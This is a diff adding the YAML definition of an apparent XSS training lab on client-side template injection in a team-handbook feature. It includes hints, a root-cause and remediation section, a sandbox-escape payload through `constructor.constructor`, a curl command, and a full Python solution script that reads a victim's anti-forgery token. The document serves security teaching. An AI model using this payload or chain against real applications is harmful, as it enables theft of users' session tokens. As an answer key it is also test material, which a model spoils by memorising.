@@ -1,0 +1,243 @@
+id: rest-ins-team-handbook-template
+order: 63
+title: Handbook revisions and a client-side template
+category: rest-api
+technique: framework
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: insane
+summary: Each team publishes a handbook; its placeholders are filled in by the page. Revisions come from the API, publishing happens on a page.
+description: |
+  Each team has a **handbook** (Handbooks in the sidebar). Its text may use placeholders such as
+  `{{ team.members }}`, which the handbook page fills in. Alex leads **Product Design**. Revisions are written through
+  the REST API and encoded as HTML when they are saved; only the team lead can publish one, on a page.
+
+  This is a chain: find where revisions are written and published, find what a placeholder can do on the handbook
+  page, and publish it for the whole team to read.
+
+  **Objective:** read **Priya Shah**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Priya reads the Product Design handbook solves the lab; the solution script prints it.
+application:
+  feature: Team handbooks (placeholders filled in by the page)
+  route: /teams/design/handbook
+  method: POST /api/v2/teams/:slug/handbook/revisions (store) → POST …/revisions/:id/publish (page) → GET /teams/:slug/handbook (template)
+vulnerable_input:
+  source: JSON body of POST /api/v2/teams/:slug/handbook/revisions
+  name: body ({{ }} placeholders)
+output_context: Client-side template expressions compiled by the page script (inside a with/Proxy "sandbox")
+sink: evaluate() in src/client/pages/handbook.js — new Function('scope', 'with (scope) { return (' + expr + '); }')
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-1336
+    name: Improper Neutralization of Special Elements Used in a Template Engine
+  - id: CWE-95
+    name: Eval Injection
+learning_objectives:
+- Recognise client-side template injection behind HTML encoding.
+- Escape a scope-shadowing expression sandbox through the prototype chain.
+- Combine an API write with a page-only publish step.
+prerequisites:
+- Completed "Client-side template injection in the team overview".
+- Completed a Very Hard REST API lab.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: A dialog opens while Priya views /teams/design/handbook (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/teams/design/handbook$
+  victim_steps:
+  - login: victim
+  - goto: /teams/design/handbook
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-ins-team-handbook-template). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "rest-ins-team-handbook-template", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/client/pages/handbook.js
+  region: lab:rest-ins-team-handbook-template
+  vulnerable: 'Placeholders are compiled with new Function inside with(Proxy): every name reads as undefined, but the scope object keeps its prototype.'
+  secure: A placeholder is a dotted path looked up as data (own properties only); nothing is compiled.
+  secure_reference: services/app/src/client/pages/handbook.js (#region lab:rest-ins-team-handbook-template, secure branch)
+  data_flow:
+  - 'Way in: as Design lead, /teams/design/handbook shows "Edit handbook" → /teams/design/handbook/revisions, which names the API'
+  - 'Source: POST /api/v2/teams/design/handbook/revisions {"body": "… {{ constructor.constructor(''…'')() }}"} → revision id'
+  - 'Encoding: handbookHtml() HTML-encodes the text — {{ }} and the expression survive as text'
+  - 'Publish (page): POST /teams/design/handbook/revisions/:id/publish'
+  - 'Sink: the handbook page reads text nodes (entities decoded) and compiles each {{ expr }}; constructor → Object, Object.constructor → Function, which runs in global scope'
+  root_cause: |
+    Template expressions from stored content were compiled as code. HTML encoding protects HTML, not a template
+    language, and a with/Proxy "sandbox" does not stop property access through the prototype chain.
+  remediation: |
+    Never compile stored content. Resolve placeholders as data (a fixed set of names or dotted paths over own
+    properties), or render the handbook on the server with a template engine that does not evaluate code.
+hints:
+- Only team leads see "Edit handbook". The revisions page says where revisions come from.
+- 'HTML encoding is applied when the revision is saved. What does the handbook page read: HTML or text?'
+- 'Inside a placeholder, window and alert are undefined. The scope is still an ordinary object: what is its constructor''s constructor?'
+solution:
+  payload: '{{ constructor.constructor(''alert(document.querySelector("meta[name=csrf-token]").content)'')() }}'
+  walkthrough: |
+    1. **Way in.** Alex leads Product Design: `/teams/design/handbook` shows **Edit handbook**, which lists revisions
+       and says they are written with `POST /api/v2/teams/design/handbook/revisions` (documented in
+       `/api/v2/openapi.json`; "{{ team.members }} and {{ team.projects }} are filled in when the handbook is shown").
+    2. Probe the template on a test revision you publish and read yourself: `{{ 7*7 }}` shows `49` (an expression is
+       compiled), `{{ alert(1) }}` and `{{ window }}` show nothing (every name is shadowed), `{{ constructor.name }}`
+       shows `Object` (the scope object has a prototype).
+    3. **Key API step.** Write a revision whose placeholder reaches `Function` through the prototype chain (the API
+       HTML-encodes the quotes; the page reads text, so they come back):
+       ```
+       curl -X POST http://localhost:8280/api/v2/teams/design/handbook/revisions -H "Authorization: Bearer $KEY" \
+         -H "Content-Type: application/json" -d '{"body": "Design reviews are on Thursdays at 10:00 (Lisbon). Bring work in progress, not finished work.\n\nWe are {{ team.members }} people. {{ constructor.constructor('\''alert(document.querySelector(\"meta[name=csrf-token]\").content)'\'')() }}"}'
+       ```
+       → `201` with the revision id (for example `3`).
+    4. **Page step.** Open `/teams/design/handbook/revisions/3` and select **Publish** (lead only; there is no API).
+    5. **Victim.** Run the victim simulation: Priya opens the handbook, the page compiles the placeholder, and the
+       dialog shows Priya's anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """Handbook revisions and a client-side template: solution script.
+
+    Chain: as the Design lead, find that revisions are written through the API -> write a revision whose
+    placeholder escapes the template sandbox -> publish it on the revision page -> Priya opens the handbook; the
+    script in Priya's browser shows Priya's anti-forgery token."""
+    LAB = 'rest-ins-team-handbook-template'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Alex leads Product Design: the handbook page offers "Edit handbook"; revisions come from the API.')
+    text, _ = alex.page('/teams/design/handbook')
+    print('   Edit handbook link:', 'id="handbook-edit"' in text)
+    _, _, body = alex.get_json('/api/v2/teams/design/handbook/revisions')
+    print('   revisions:', [r['id'] for r in body['data']])
+
+    step('2. A revision with a placeholder that leaves the sandbox: every name is undefined, but the scope object')
+    print('   still has a prototype, and constructor.constructor is Function.')
+    code = "alert(document.querySelector(\"meta[name=csrf-token]\").content)"
+    text = ('Design reviews are on Thursdays at 10:00 (Lisbon). Bring work in progress, not finished work.\n\n'
+            f"We are {{{{ team.members }}}} people. {{{{ constructor.constructor('{code}')() }}}}")
+    status, _, body = alex.json('POST', '/api/v2/teams/design/handbook/revisions', {'body': text})
+    rev = body['data']['id']
+    print('  ', status, f'revision #{rev}:', body['data']['body_html'][-120:])
+
+    step('3. Publish it on the revision page (lead only).')
+    alex.page(f'/teams/design/handbook/revisions/{rev}')
+    _, url = alex.form(f'/teams/design/handbook/revisions/{rev}/publish', {})
+    print('  ', url)
+
+    step('4. Priya opens the Design handbook.')
+    hits = run_victim()
+    if hits:
+        print(f"Priya's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /teams/design/handbook
+  - api:
+      method: POST
+      path: /api/v2/teams/design/handbook/revisions
+      json:
+        body: |-
+          Design reviews are on Thursdays at 10:00 (Lisbon). Bring work in progress, not finished work.
+
+          We are {{ team.members }} people. {{ constructor.constructor('alert(document.querySelector("meta[name=csrf-token]").content)')() }}
+  - goto: /teams/design/handbook/revisions/3
+  - post:
+      path: /teams/design/handbook/revisions/3/publish
+      form: {}
